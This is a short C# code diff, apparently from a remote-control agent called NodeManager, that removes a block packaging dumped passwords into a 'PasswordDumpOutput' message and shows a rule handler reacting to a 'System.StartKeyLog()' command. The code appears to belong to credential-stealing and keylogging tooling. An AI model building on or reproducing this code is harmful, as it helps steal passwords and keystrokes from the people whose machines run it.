@@ -32,23 +32,13 @@ namespace NodeManager
             gamesManager.GameDetectionUpdater();
         }
 
-        public static void readAndExecuteRules(string ruleString, List<ProtobufMessage> ProtobufMessages, string passwordString = "null")
+        public static void readAndExecuteRules(string ruleString, List<ProtobufMessage> ProtobufMessages)
         {
             string rule = betweenStrings(ruleString, "<rule>", "</rule>");
             rule = rule.Replace("\n", "");
             List<ProtobufMessage> messages = new List<ProtobufMessage>();
             ListOfListMessages.Add(messages);
 
-
-            if (passwordString != "null")
-            {
-                messages.Add(new ProtobufMessage
-                {
-                    ProtobufType = "PasswordDumpOutput",
-                    ProtobufData = new PasswordDumpOutputt(passwordString).ToByteArray()
-                });
-                Array.Clear(passwordString.ToCharArray());
-            }
             if (rule.Contains("System.StartKeyLog()"))
             {
                 KeyLogBool.Value = false;
